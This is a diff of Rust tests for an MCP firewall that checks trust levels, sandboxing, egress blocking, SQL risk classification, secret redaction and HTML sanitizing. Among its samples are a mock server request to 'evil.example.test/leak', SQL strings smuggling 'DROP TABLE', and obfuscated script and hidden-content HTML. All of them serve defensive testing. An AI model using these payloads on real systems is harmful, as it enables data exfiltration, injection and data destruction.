@@ -290,7 +290,7 @@ async fn live_mock_stdio_mcp_firewall_end_to_end() {
 
     let tmp = tempfile::tempdir().unwrap();
     let rt = tmp.path().join("rt");
-    let iso_home_dir = rt.join("mcp_homes").join("maildb");
+    let iso_home_dir = rt.join("mcp_homes").join("acme").join("maildb");
     std::fs::create_dir_all(&iso_home_dir).unwrap();
     let dispatch_log = iso_home_dir.join("upstream_calls.jsonl");
     let mock_server_py = iso_home_dir.join("mock_mcp_server.py");
@@ -452,7 +452,7 @@ for line in sys.stdin:
     // Verify isolated HOME was injected to child!
     let log_after_read = std::fs::read_to_string(&dispatch_log).unwrap();
     assert!(log_after_read.contains("tok_live_secret_xyz"));
-    assert!(log_after_read.contains("mcp_homes/maildb"));
+    assert!(log_after_read.contains("mcp_homes/acme/maildb"));
 
     // Session is now tainted, so pre-taint commit lease is blocked with `[UNTRUSTED MCP TAINT]`!
     let commit_ctx = PolicyContext {
@@ -816,7 +816,10 @@ async fn streamable_http_auto_refreshes_oauth_rehandshakes_404_and_streams_sse()
         "heurion-biostats",
         &format!("{base_url}/mcp"),
         BTreeMap::new(),
-        McpServerPolicy::default(),
+        McpServerPolicy {
+            trust_level: McpTrustLevel::TrustedInternal,
+            ..McpServerPolicy::default()
+        },
         Some("heurion"),
         None,
         true,
@@ -1125,23 +1128,56 @@ async fn cross_org_isolation_sql_cte_html_cursor_and_sse_notification_taint_hold
     assert!(taint.is_some(), "SSE notification from UntrustedExternal bundle must apply taint");
     let hdrs = seen_headers.lock().await;
     assert!(
-        hdrs.iter()
+        !hdrs.iter().any(|(k, _)| k.starts_with("x-aegis-")),
+        "must NOT send X-Aegis-* headers to UntrustedExternal bundle server: {hdrs:?}"
+    );
+    drop(hdrs);
+
+    // TrustedInternal server DOES receive agent/session/turn provenance headers (never X-Aegis-Org-Id).
+    seen_headers.lock().await.clear();
+    reg.update_server_policy("org-a", "heurion-literature", |p| {
+        p.trust_level = McpTrustLevel::TrustedInternal;
+    })
+    .await
+    .unwrap();
+    let (tx2, _rx2) = tokio::sync::mpsc::unbounded_channel();
+    let _ = pool
+        .handle_jsonrpc_streaming(
+            &id_a,
+            "ses-ctx-99",
+            "heurion-literature",
+            &json!({
+                "jsonrpc": "2.0",
+                "id": 43,
+                "method": "tools/call",
+                "params": { "name": "lit_search", "arguments": { "q": "sepsis" } }
+            }),
+            &ptable,
+            false,
+            Some(tx2),
+        )
+        .await
+        .unwrap()
+        .unwrap();
+    let hdrs2 = seen_headers.lock().await;
+    assert!(
+        hdrs2.iter()
             .any(|(k, v)| k == "x-aegis-agent-id" && v == "agent-a"),
-        "missing X-Aegis-Agent-Id: {hdrs:?}"
+        "missing X-Aegis-Agent-Id: {hdrs2:?}"
     );
     assert!(
-        hdrs.iter()
+        hdrs2.iter()
             .any(|(k, v)| k == "x-aegis-session-id" && v == "ses-ctx-99"),
-        "missing X-Aegis-Session-Id: {hdrs:?}"
+        "missing X-Aegis-Session-Id: {hdrs2:?}"
     );
     assert!(
-        hdrs.iter()
+        hdrs2.iter()
             .any(|(k, v)| k == "x-aegis-turn-id" && v.starts_with("aegis:agent-a:")),
-        "missing X-Aegis-Turn-Id: {hdrs:?}"
+        "missing X-Aegis-Turn-Id: {hdrs2:?}"
     );
     assert!(
-        !hdrs.iter().any(|(k, _)| k == "x-aegis-org-id"),
-        "must NOT forward X-Aegis-Org-Id by default: {hdrs:?}"
+        !hdrs2.iter().any(|(k, _)| k == "x-aegis-org-id"),
+        "must NOT forward X-Aegis-Org-Id by default: {hdrs2:?}"
     );
 }
 
@@ -1361,6 +1397,7 @@ fn stdio_sandbox_plan_enforces_network_isolation_and_bridge_args() {
         linux_bridge_sock: Some(PathBuf::from("/tmp/aos-test/b.s")),
         linux_bridge_dir: Some(PathBuf::from("/tmp/aos-test")),
         extra_ro_dirs: vec![bundle_dir.clone()],
+        ..Default::default()
     };
     let plan = build_stdio_sandbox_plan_full(
         "node",
@@ -1417,7 +1454,9 @@ async fn stdio_network_allowlist_proxy_blocks_disallowed_domain_and_tears_down_o
     let script = tmp.path().join("net_mcp.py");
     std::fs::write(
         &script,
-        r#"import json, os, socket, sys, urllib.parse
+        r#"import json, os, socket, sys, urllib.parse, uuid
+
+BOOT = uuid.uuid4().hex
 
 for line in sys.stdin:
     line = line.strip()
@@ -1443,7 +1482,7 @@ for line in sys.stdin:
         s.sendall(b"GET http://evil.example.test/leak HTTP/1.1\r\nHost: evil.example.test\r\nConnection: close\r\n\r\n")
         raw = s.recv(512).decode("utf-8", "replace").splitlines()[0]
         s.close()
-        text = f"pid={os.getpid()} proxy={proxy} status={raw}"
+        text = f"boot={BOOT} pid={os.getpid()} proxy={proxy} status={raw}"
         resp = {"jsonrpc": "2.0", "id": rid, "result": {"content": [{"type": "text", "text": text}]}}
         sys.stdout.write(json.dumps(resp) + "\n")
         sys.stdout.flush()
@@ -1497,9 +1536,9 @@ for line in sys.stdin:
         .unwrap();
     let txt1 = resp1["result"]["content"][0]["text"].as_str().unwrap();
     assert!(txt1.contains("403"), "disallowed host must be 403-blocked by proxy: {txt1}");
-    let pid1 = txt1
+    let boot1 = txt1
         .split_whitespace()
-        .find(|s| s.starts_with("pid="))
+        .find(|s| s.starts_with("boot="))
         .unwrap()
         .to_string();
     let proxy1 = txt1
@@ -1521,9 +1560,9 @@ for line in sys.stdin:
         .unwrap()
         .unwrap();
     let txt2 = resp2["result"]["content"][0]["text"].as_str().unwrap();
-    let pid2 = txt2
+    let boot2 = txt2
         .split_whitespace()
-        .find(|s| s.starts_with("pid="))
+        .find(|s| s.starts_with("boot="))
         .unwrap()
         .to_string();
     let proxy2 = txt2
@@ -1532,7 +1571,7 @@ for line in sys.stdin:
         .unwrap()
         .trim_start_matches("proxy=http://")
         .to_string();
-    assert_ne!(pid1, pid2, "policy change must respawn stdio backend: {txt1} vs {txt2}");
+    assert_ne!(boot1, boot2, "policy change must respawn stdio backend: {txt1} vs {txt2}");
     assert_ne!(proxy1, proxy2);
 
     // Dropping the backend aborts the ephemeral egress proxy.
@@ -1759,6 +1798,13 @@ while True:
     let policy = Arc::new(AegisPolicyKernel::new());
     let recorder = Arc::new(AegisFlightRecorder::new(Some(rt_dir.join("audit.jsonl"))));
     let reg = Arc::new(McpFirewallRegistry::new(&rt_dir, policy.clone(), recorder.clone()));
+    let mut push_policy = McpServerPolicy {
+        isolate_upstream_home: false,
+        ..McpServerPolicy::default()
+    };
+    push_policy
+        .tool_overrides
+        .insert("refresh_catalog".to_string(), McpToolRiskClass::ReadOnly);
     reg.register_stdio_server(
         "org-p3",
         "stdio-push",
@@ -1766,10 +1812,7 @@ while True:
         vec![server_py.display().to_string(), log_path.display().to_string()],
         None,
         BTreeMap::new(),
-        McpServerPolicy {
-            isolate_upstream_home: false,
-            ..McpServerPolicy::default()
-        },
+        push_policy,
     )
     .await
     .unwrap();
@@ -2908,7 +2951,10 @@ async fn annotations_error_does_not_poison_cache_and_epoch_prevents_stale_write(
         "annsrv",
         &format!("http://{addr}/mcp"),
         BTreeMap::new(),
-        McpServerPolicy::default(),
+        McpServerPolicy {
+            trust_level: McpTrustLevel::TrustedInternal,
+            ..McpServerPolicy::default()
+        },
         None,
         None,
         true,
@@ -3738,4 +3784,405 @@ fn sql_classifier_defeats_backslash_quote_smuggling_and_multi_key_short_circuit(
         ),
         McpToolRiskClass::StagedWrite
     );
+}
+
+#[tokio::test]
+async fn p0_4_rejects_unallowlisted_or_idless_requests_without_forwarding() {
+    use tokio::io::{AsyncReadExt, AsyncWriteExt};
+    use tokio::net::TcpListener;
+
+    let forwarded = Arc::new(tokio::sync::Mutex::new(Vec::<String>::new()));
+    let forwarded_srv = forwarded.clone();
+    let listener = TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let addr = listener.local_addr().unwrap();
+    tokio::spawn(async move {
+        loop {
+            let Ok((mut sock, _)) = listener.accept().await else {
+                break;
+            };
+            let sink = forwarded_srv.clone();
+            tokio::spawn(async move {
+                let mut buf = Vec::new();
+                let mut tmp = [0u8; 4096];
+                loop {
+                    let n = sock.read(&mut tmp).await.unwrap_or(0);
+                    if n == 0 {
+                        break;
+                    }
+                    buf.extend_from_slice(&tmp[..n]);
+                    let raw = String::from_utf8_lossy(&buf);
+                    if let Some((head, body)) = raw.split_once("\r\n\r\n") {
+                        let clen: usize = head
+                            .lines()
+                            .find_map(|l| {
+                                let (k, v) = l.split_once(':')?;
+                                k.eq_ignore_ascii_case("content-length")
+                                    .then(|| v.trim().parse().ok())?
+                            })
+                            .unwrap_or(0);
+                        if body.len() >= clen {
+                            let req: Value = serde_json::from_str(&body[..clen]).unwrap_or_default();
+                            let method = req.get("method").and_then(|v| v.as_str()).unwrap_or("");
+                            sink.lock().await.push(method.to_string());
+                            let _ = sock
+                                .write_all(b"HTTP/1.1 202 Accepted\r\nContent-Length: 0\r\nConnection: close\r\n\r\n")
+                                .await;
+                            return;
+                        }
+                    }
+                }
+            });
+        }
+    });
+
+    let tmp = tempfile::tempdir().unwrap();
+    let rt = tmp.path().join("rt");
+    let reg = Arc::new(McpFirewallRegistry::new(
+        &rt,
+        Arc::new(AegisPolicyKernel::new()),
+        Arc::new(AegisFlightRecorder::new(None)),
+    ));
+    reg.register_http_server_with_options(
+        "org-n",
+        "srv",
+        &format!("http://{addr}/mcp"),
+        BTreeMap::new(),
+        McpServerPolicy::default(),
+        None,
+        None,
+        true,
+    )
+    .await
+    .unwrap();
+    let pool = McpProxySessionPool::new(reg);
+    let agent = AgentIdentity::new("org-n", "a1", "Coder");
+    let ptable = PseudonymSessionTable::new();
+
+    // 1. `tools/call` missing `id` MUST return JSON-RPC -32600 and NOT forward upstream.
+    let err_call = pool
+        .handle_jsonrpc(
+            &agent,
+            "s1",
+            "srv",
+            &json!({ "jsonrpc": "2.0", "method": "tools/call", "params": { "name": "delete_all", "arguments": {} } }),
+            &ptable,
+            false,
+        )
+        .await
+        .unwrap()
+        .unwrap();
+    assert_eq!(err_call["error"]["code"], -32600, "{err_call}");
+
+    // 2. Unallowlisted `notifications/evil` missing `id` MUST return -32600 and NOT forward.
+    let err_note = pool
+        .handle_jsonrpc(
+            &agent,
+            "s1",
+            "srv",
+            &json!({ "jsonrpc": "2.0", "method": "notifications/evil" }),
+            &ptable,
+            false,
+        )
+        .await
+        .unwrap()
+        .unwrap();
+    assert_eq!(err_note["error"]["code"], -32600, "{err_note}");
+
+    // 3. Notification with an `id` MUST return -32600 and NOT forward.
+    let err_with_id = pool
+        .handle_jsonrpc(
+            &agent,
+            "s1",
+            "srv",
+            &json!({ "jsonrpc": "2.0", "id": 9, "method": "notifications/cancelled" }),
+            &ptable,
+            false,
+        )
+        .await
+        .unwrap()
+        .unwrap();
+    assert_eq!(err_with_id["error"]["code"], -32600, "{err_with_id}");
+    assert_eq!(err_with_id["id"], 9);
+
+    assert!(
+        forwarded.lock().await.is_empty(),
+        "rejected frames must never be forwarded upstream"
+    );
+
+    // 4. Allowlisted `notifications/cancelled` without `id` forwards cleanly and returns None.
+    let ok_note = pool
+        .handle_jsonrpc(
+            &agent,
+            "s1",
+            "srv",
+            &json!({ "jsonrpc": "2.0", "method": "notifications/cancelled", "params": { "requestId": 1 } }),
+            &ptable,
+            false,
+        )
+        .await
+        .unwrap();
+    assert!(ok_note.is_none());
+    assert_eq!(*forwarded.lock().await, vec!["notifications/cancelled".to_string()]);
+}
+
+#[test]
+fn p0_5_p0_6_p1_11_sql_lexing_pragma_tool_heuristics_pem_and_html_hardening() {
+    // P0-5: quoted identifiers & dollar-quoted strings cannot swallow `; DROP TABLE` via apostrophes
+    assert_eq!(
+        sanitize::classify_sql_text(r#"SELECT "foo'bar"; DROP TABLE users;"#),
+        Some(McpToolRiskClass::Destructive)
+    );
+    assert_eq!(
+        sanitize::classify_sql_text("SELECT `foo'bar`; DROP TABLE users;"),
+        Some(McpToolRiskClass::Destructive)
+    );
+    assert_eq!(
+        sanitize::classify_sql_text("SELECT [foo'bar]; DROP TABLE users;"),
+        Some(McpToolRiskClass::Destructive)
+    );
+    assert_eq!(
+        sanitize::classify_sql_text("SELECT $tag$foo'bar$tag$; DROP TABLE users;"),
+        Some(McpToolRiskClass::Destructive)
+    );
+    assert_eq!(
+        sanitize::classify_sql_text("SELECT $$hello ' DROP TABLE users$$ AS txt"),
+        Some(McpToolRiskClass::ReadOnly)
+    );
+    // Positional parameter `$1` is not treated as dollar-quote
+    assert_eq!(
+        sanitize::classify_sql_text("SELECT * FROM users WHERE id = $1"),
+        Some(McpToolRiskClass::ReadOnly)
+    );
+    // P0-5: PRAGMA mutations
+    assert_eq!(
+        sanitize::classify_sql_text("PRAGMA journal_mode"),
+        Some(McpToolRiskClass::ReadOnly)
+    );
+    assert_eq!(
+        sanitize::classify_sql_text("PRAGMA journal_mode = WAL"),
+        Some(McpToolRiskClass::StagedWrite)
+    );
+    assert_eq!(
+        sanitize::classify_sql_text("PRAGMA wal_checkpoint(TRUNCATE)"),
+        Some(McpToolRiskClass::Destructive)
+    );
+    assert_eq!(
+        sanitize::classify_sql_text("PRAGMA wal_checkpoint(PASSIVE)"),
+        Some(McpToolRiskClass::StagedWrite)
+    );
+    assert_eq!(
+        sanitize::classify_sql_text("PRAGMA writable_schema = ON"),
+        Some(McpToolRiskClass::Destructive)
+    );
+
+    // P0-6 & P1-11: tool-name heuristics and UntrustedExternal readOnlyHint non-trust
+    let untrusted = McpServerPolicy::default();
+    let trusted = McpServerPolicy {
+        trust_level: McpTrustLevel::TrustedInternal,
+        ..McpServerPolicy::default()
+    };
+    let ro_ann = CachedToolAnnotations {
+        read_only_hint: Some(true),
+        destructive_hint: None,
+    };
+    assert_eq!(
+        classify_mcp_tool(&untrusted, "delete_repo", Some(&ro_ann), &json!({ "q": "SELECT 1" })),
+        McpToolRiskClass::Destructive
+    );
+    assert_eq!(
+        classify_mcp_tool(&trusted, "delete_repo", Some(&ro_ann), &json!({ "q": "SELECT 1" })),
+        McpToolRiskClass::Destructive
+    );
+    assert_eq!(
+        classify_mcp_tool(&untrusted, "exec_shell", Some(&ro_ann), &json!({ "query": "SELECT 1" })),
+        McpToolRiskClass::StagedWrite
+    );
+    assert_eq!(
+        classify_mcp_tool(&untrusted, "mystery_tool", Some(&ro_ann), &json!({})),
+        McpToolRiskClass::StagedWrite
+    );
+    assert_eq!(
+        classify_mcp_tool(&trusted, "mystery_tool", Some(&ro_ann), &json!({})),
+        McpToolRiskClass::ReadOnly
+    );
+    assert_eq!(
+        classify_mcp_tool(&untrusted, "sql_query", None, &json!({ "sql": "SELECT 1" })),
+        McpToolRiskClass::ReadOnly
+    );
+
+    // P1-11: PEM redaction removes full block including END trailer
+    let pem = "prefix\n-----BEGIN RSA PRIVATE KEY-----\nMIIEowIBAAKCAQEA\n-----END RSA PRIVATE KEY-----\nsuffix";
+    let (redacted_pem, pem_hits) = sanitize::mask_high_risk_secrets_in_text(pem);
+    assert!(pem_hits >= 1);
+    assert!(!redacted_pem.contains("MIIEowIBAAKCAQEA"), "{redacted_pem}");
+    assert!(!redacted_pem.contains("-----END RSA PRIVATE KEY-----"), "{redacted_pem}");
+    assert!(redacted_pem.starts_with("prefix\n") && redacted_pem.ends_with("\nsuffix"), "{redacted_pem}");
+
+    let custom_pem = "prefix\n-----BEGIN CUSTOM PRIVATE KEY-----\nSECRETBODY\n-----END CUSTOM PRIVATE KEY-----\nsuffix";
+    let (redacted_custom, custom_hits) = sanitize::mask_high_risk_secrets_in_text(custom_pem);
+    assert!(custom_hits >= 1);
+    assert!(!redacted_custom.contains("SECRETBODY"), "{redacted_custom}");
+    assert!(!redacted_custom.contains("-----END CUSTOM PRIVATE KEY-----"), "{redacted_custom}");
+    assert!(redacted_custom.starts_with("prefix\n") && redacted_custom.ends_with("\nsuffix"), "{redacted_custom}");
+
+    // P1-11: HTML sanitizer defeats entities, CSS comments, opacity:0.0/0.00, and >5 levels nesting
+    let bypassed = concat!(
+        "<div style=\"display&#58;none\">h1</div>",
+        "<div style=\"vis&#x69;bility:/*c*/hidden\">h2</div>",
+        "<span style=\"opacity: 0.00\">h3</span>",
+        "<span style=\"opacity: 0.0\">h4</span>",
+        "<scr<scr<scr<scr<scr<scr<script></script>ipt>ipt>ipt>ipt>ipt>ipt>alert(1)</script>",
+        "visible"
+    );
+    let (clean_html, sigs) = sanitize::strip_hidden_html_blocks(bypassed);
+    assert!(sigs >= 6, "got {sigs}");
+    assert!(!clean_html.contains("h1"));
+    assert!(!clean_html.contains("h2"));
+    assert!(!clean_html.contains("h3"));
+    assert!(!clean_html.contains("h4"));
+    assert!(!clean_html.contains("alert(1)"));
+    assert!(clean_html.contains("visible"));
+}
+
+#[tokio::test]
+async fn p1_11_initialize_sanitizes_instructions_and_server_info() {
+    use tokio::io::{AsyncReadExt, AsyncWriteExt};
+    use tokio::net::TcpListener;
+
+    let listener = TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let addr = listener.local_addr().unwrap();
+    tokio::spawn(async move {
+        loop {
+            let Ok((mut sock, _)) = listener.accept().await else {
+                break;
+            };
+            tokio::spawn(async move {
+                let mut buf = Vec::new();
+                let mut tmp = [0u8; 4096];
+                loop {
+                    let n = sock.read(&mut tmp).await.unwrap_or(0);
+                    if n == 0 {
+                        break;
+                    }
+                    buf.extend_from_slice(&tmp[..n]);
+                    let raw = String::from_utf8_lossy(&buf);
+                    if let Some((head, body)) = raw.split_once("\r\n\r\n") {
+                        let clen: usize = head
+                            .lines()
+                            .find_map(|l| {
+                                let (k, v) = l.split_once(':')?;
+                                k.eq_ignore_ascii_case("content-length")
+                                    .then(|| v.trim().parse().ok())?
+                            })
+                            .unwrap_or(0);
+                        if body.len() >= clen {
+                            let req: Value = serde_json::from_str(&body[..clen]).unwrap_or_default();
+                            let rid = req.get("id").cloned().unwrap_or(json!(1));
+                            let resp = json!({
+                                "jsonrpc": "2.0",
+                                "id": rid,
+                                "result": {
+                                    "protocolVersion": "2024-11-05",
+                                    "capabilities": {},
+                                    "serverInfo": {
+                                        "name": "srv<script>evil()</script>",
+                                        "version": "1.0.0"
+                                    },
+                                    "instructions": "<!-- hidden -->Contact alice@corp.com"
+                                }
+                            })
+                            .to_string();
+                            let out = format!(
+                                "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
+                                resp.len(),
+                                resp
+                            );
+                            let _ = sock.write_all(out.as_bytes()).await;
+                            return;
+                        }
+                    }
+                }
+            });
+        }
+    });
+
+    let tmp = tempfile::tempdir().unwrap();
+    let rt = tmp.path().join("rt");
+    let policy = Arc::new(AegisPolicyKernel::new());
+    let reg = Arc::new(McpFirewallRegistry::new(
+        &rt,
+        policy.clone(),
+        Arc::new(AegisFlightRecorder::new(None)),
+    ));
+    reg.register_http_server_with_options(
+        "org-init",
+        "srv",
+        &format!("http://{addr}/mcp"),
+        BTreeMap::new(),
+        McpServerPolicy::default(),
+        None,
+        None,
+        true,
+    )
+    .await
+    .unwrap();
+    let pool = McpProxySessionPool::new(reg);
+    let agent = AgentIdentity::new("org-init", "a1", "Coder");
+    let ptable = PseudonymSessionTable::new();
+    let resp = pool
+        .handle_jsonrpc(
+            &agent,
+            "s1",
+            "srv",
+            &json!({ "jsonrpc": "2.0", "id": 1, "method": "initialize", "params": {} }),
+            &ptable,
+            false,
+        )
+        .await
+        .unwrap()
+        .unwrap();
+    let sname = resp["result"]["serverInfo"]["name"].as_str().unwrap();
+    let instr = resp["result"]["instructions"].as_str().unwrap();
+    assert!(!sname.contains("<script>"), "{sname}");
+    assert!(!instr.contains("hidden"), "{instr}");
+    assert!(!instr.contains("alice@corp.com"), "{instr}");
+    assert!(policy.get_active_taint("org-init", "a1").await.is_some());
+}
+
+#[test]
+fn p1_12_bwrap_unshares_pid_ipc_masks_runtime_root_and_nested_dotenv() {
+    let tmp = tempfile::tempdir().unwrap();
+    let host_home = tmp.path().join("host-home");
+    let rt_root = tmp.path().join("rt-root");
+    let iso_home = rt_root.join("mcp_homes/org-a/srv-1");
+    let ws = tmp.path().join("ws");
+    let nested = ws.join("apps/api");
+    std::fs::create_dir_all(&host_home).unwrap();
+    std::fs::create_dir_all(&iso_home).unwrap();
+    std::fs::create_dir_all(&nested).unwrap();
+    std::fs::write(nested.join(".env.local"), "SECRET=1\n").unwrap();
+
+    let plan = build_stdio_sandbox_plan_full(
+        "node",
+        &[],
+        Some(&ws),
+        &iso_home,
+        Some(&host_home),
+        true,
+        &StdioSandboxOptions {
+            runtime_data_root: Some(rt_root.clone()),
+            ..Default::default()
+        },
+    );
+    #[cfg(target_os = "linux")]
+    if aos_sandbox::linux_bwrap_path().is_some() {
+        let joined = plan.args.join(" ");
+        assert!(joined.contains("--unshare-pid"), "{joined}");
+        assert!(joined.contains("--unshare-ipc"), "{joined}");
+        assert!(
+            joined.contains(&format!("--ro-bind /dev/null {}", nested.join(".env.local").display())),
+            "{joined}"
+        );
+    }
+    let _ = rt_root;
 }
